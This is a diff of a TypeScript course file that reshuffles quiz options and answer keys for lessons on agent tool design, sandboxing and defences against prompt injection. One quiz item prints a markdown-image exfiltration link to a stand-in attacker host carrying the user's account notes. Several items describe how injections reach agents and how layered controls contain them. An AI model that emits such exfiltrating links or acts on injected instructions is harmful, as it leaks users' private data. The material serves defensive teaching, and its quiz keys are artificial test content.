@@ -110,22 +110,14 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "Your agent keeps passing \"next Tuesday\" into a date parameter. What's the best fix?",
-        [
-          "Add \"please be careful with dates\" to the system prompt",
-          "State the exact format in the schema and description, and validate it in the tool with a helpful error",
-          "Rename the parameter from date to d",
-        ],
+        ["Rename the parameter from date to due_date and trust the model to infer the format", "Spell out the exact format in the schema and validate with a helpful error", "Add a line to the system prompt telling the model to be careful with dates"],
         1,
         "Put the contract where the model reads it, and enforce it in code. A clear validation error lets the model correct itself on the next call.",
       ),
       quiz(
         "How do you know a description change actually helped?",
-        [
-          "Run an eval of realistic tasks and compare tool choice and argument accuracy before and after",
-          "Read the new description and check that it sounds clearer",
-          "Ask the model whether it likes the new description",
-        ],
-        0,
+        ["Read it to a teammate and check that it sounds clearer to them", "Run the same realistic tasks before and after and compare the results", "Ask the model whether it finds the new description clearer"],
+        1,
         "Tool definitions are prompts, so treat them like prompts: test changes on a fixed set of tasks and measure.",
       ),
       cel("Schema Smith", 35, "Your tools now explain themselves."),
@@ -191,12 +183,8 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "A downstream API sometimes times out for a second. Who should handle that?",
-        [
-          "The model: return the timeout and let it decide every time",
-          "The user: show them the timeout so they can try again",
-          "The tool: retry with backoff internally, and only report if it still fails",
-        ],
-        2,
+        ["The model: return the timeout and let it decide each time", "The tool: retry with backoff, and only report if it still fails", "The user: show them the timeout so they can try again"],
+        1,
         "Transient faults are mechanical, so handle them in code. Save the model's attention for errors that need judgment.",
       ),
       cel("Error Whisperer", 30, "Your tools now fail in ways agents can fix."),
@@ -301,11 +289,7 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "Why derive the idempotency key from the intent (order + run) rather than generating a random one per call?",
-        [
-          "Random keys are slower to generate",
-          "Payment providers reject random keys",
-          "A retry of the same intent must reuse the key, or deduplication can't work",
-        ],
+        ["Random keys can collide across customers and merge two orders", "Providers cap how many distinct keys one account can use per day", "A retry of the same intent has to reuse the key to be deduplicated"],
         2,
         "If every attempt gets a new key, the server sees two different requests and happily processes both.",
       ),
@@ -361,11 +345,7 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "Two connected servers both expose a tool named search. What's the cleanest fix?",
-        [
-          "Keep both and let the model pick at random",
-          "Prefix by service, for example slack_search and drive_search, with descriptions that say what each covers",
-          "Delete one of the servers",
-        ],
+        ["Keep both and add a prompt line telling the model which one to prefer", "Prefix by service (slack_search, drive_search) and say what each covers", "Keep both and let the model try each until one returns something"],
         1,
         "Namespacing removes the collision and tells the model which system each tool touches.",
       ),
@@ -419,11 +399,7 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "Which agent most needs a strong sandbox?",
-        [
-          "A chatbot that only answers from a fixed FAQ",
-          "An agent that writes and runs code from issues filed by the public",
-          "A summarizer with no tools",
-        ],
+        ["An internal assistant that drafts emails for one trusted employee", "An agent that writes and runs code from issues filed by the public", "A research agent that reads public web pages and writes a summary"],
         1,
         "Running code plus untrusted input is the classic recipe. That's exactly where the boundary has to hold.",
       ),
@@ -539,11 +515,7 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "Why use an egress proxy with a domain allowlist instead of only an IP firewall?",
-        [
-          "Proxies make downloads faster",
-          "Policies can name domains, and every request gets logged, while IPs behind CDNs change constantly",
-          "IP firewalls don't work inside containers",
-        ],
+        ["Proxies give faster downloads by caching the packages the agent fetches", "Rules can name domains and requests get logged, while CDN IPs keep changing", "IP firewalls can't run inside containers, so a proxy is the only option"],
         1,
         "Domain-level rules match how you think about trust, and the log shows exactly what the agent tried to reach.",
       ),
@@ -619,12 +591,8 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "Which credential setup is safest for an agent that opens pull requests?",
-        [
-          "A token minted per task, scoped to one repo, expiring in minutes, injected by a proxy",
-          "A long-lived admin token in an environment variable",
-          "The developer's personal token, pasted into the system prompt",
-        ],
-        0,
+        ["A long-lived admin token kept in an environment variable inside the box", "A shared team token stored in a config file the agent can read", "A per-task token for one repo, expiring in minutes, injected by a proxy"],
+        2,
         "Short-lived and narrow means a leak is worth little, and proxy injection means it rarely leaks at all.",
       ),
       cel("Secret Keeper", 35, "Your agents use access without ever holding it."),
@@ -679,11 +647,7 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "Why reset the sandbox after every task?",
-        [
-          "Screenshots get blurry over time",
-          "So cookies, downloads or anything planted by a malicious page can't carry over to the next task",
-          "Browsers stop working after one task",
-        ],
+        ["Browsers slow down after a task, so a fresh start keeps runs fast", "So cookies, downloads or anything planted by a page can't carry over", "Screenshots pile up and the context window fills with old images"],
         1,
         "A clean start means one bad page can't poison future sessions or leak earlier data.",
       ),
@@ -768,11 +732,7 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "Your input classifier catches most injections in testing. What does that mean for the other layers?",
-        [
-          "You can drop the sandbox and approvals",
-          "You still need them: the attacks it misses will reach the model",
-          "You should add a second identical classifier instead",
-        ],
+        ["You can drop the other layers and spend that effort on the classifier", "Keep them: the attacks it misses will still reach the model", "Add a second identical classifier instead of other layers"],
         1,
         "\"Most\" isn't \"all\". Independent layers cover the gaps, and attackers specifically hunt for the misses.",
       ),
@@ -841,11 +801,7 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "If an injection slips past every filter, which design choice limits the damage most?",
-        [
-          "A longer system prompt with more warnings",
-          "Least privilege: the agent that reads untrusted content can't also send data outside or take irreversible actions",
-          "Using a larger model",
-        ],
+        ["A longer system prompt that spells out every attack and says never to follow them", "Least privilege: whatever reads untrusted content can't send data out or act irreversibly", "A larger, newer model that is better at noticing when it is being tricked"],
         1,
         "Assume the model can be fooled. Cutting off the exfiltration path or the risky tool turns a breach into a non-event.",
       ),
@@ -900,12 +856,8 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "A chat reply contains ![chart](https://img.attacker.example/p.png?d=<user's account notes>). Why is that dangerous?",
-        [
-          "It's not, images are harmless",
-          "The image may fail to load and look broken",
-          "The client fetches the URL automatically, sending the data out with no click",
-        ],
-        2,
+        ["Images from unknown domains can carry malware that runs on the client", "The client fetches it automatically, sending the data out with no click", "It's harmless: it's only an image, and no data leaves the page"],
+        1,
         "Rendered markdown images are a classic exfiltration channel. Only render images and links from allowed domains.",
       ),
       cel("Output Inspector", 35, "Nothing leaves your agent unchecked."),
@@ -950,11 +902,7 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "Your team approves 200 agent actions a day and has started clicking yes without looking. Best fix?",
-        [
-          "Add a second approver to every action",
-          "Auto-allow low-risk reads, and require approval only for consequential actions, shown in full",
-          "Turn approvals off, since nobody reads them anyway",
-        ],
+        ["Add a second approver to every action, so one tired click isn't enough", "Auto-allow low-risk reads and ask only for consequential actions, shown in full", "Turn approvals off and rely on logs to catch mistakes afterward"],
         1,
         "Approval fatigue is a design bug. Fewer, clearer prompts keep human attention where it counts.",
       ),
@@ -1009,12 +957,8 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "Your injection classifier blocks lots of normal customer emails. What's the best next step?",
-        [
-          "Measure it on a labeled set, tune the threshold, and route medium scores to a softer action (strip tools or ask a human) instead of blocking",
-          "Turn it off",
-          "Lower the threshold so it flags even more",
-        ],
-        0,
+        ["Turn it off for customer email, since the model should ignore injections by itself", "Measure on labeled examples, tune the threshold, and soften the action for medium scores", "Raise the threshold until the complaints stop, then stop looking at it"],
+        1,
         "Treat classifiers like any model: evaluate, tune, and use graded responses instead of a single block switch.",
       ),
       cel("Watchtower", 35, "You can spot bad patterns before they become incidents."),
@@ -1072,11 +1016,7 @@ export const ENG_TOOLS_SANDBOX_GUARD: Record<string, Lesson[]> = {
       ),
       quiz(
         "You found an injection that works. What's the most durable fix?",
-        [
-          "Add the attack's exact wording to a blocklist",
-          "Ask the model in the system prompt to never fall for that trick",
-          "Fix it at the layer level (permissions, data marking, output rules) and add variants to the regression suite",
-        ],
+        ["Add the attack's exact wording to a blocklist and re-run the same test", "Ask the model in the system prompt to never fall for that kind of trick", "Fix the layer behind it and add variants of the attack to the regression suite"],
         2,
         "String patches get bypassed with a reworded attack. Structural fixes plus regression tests hold up.",
       ),
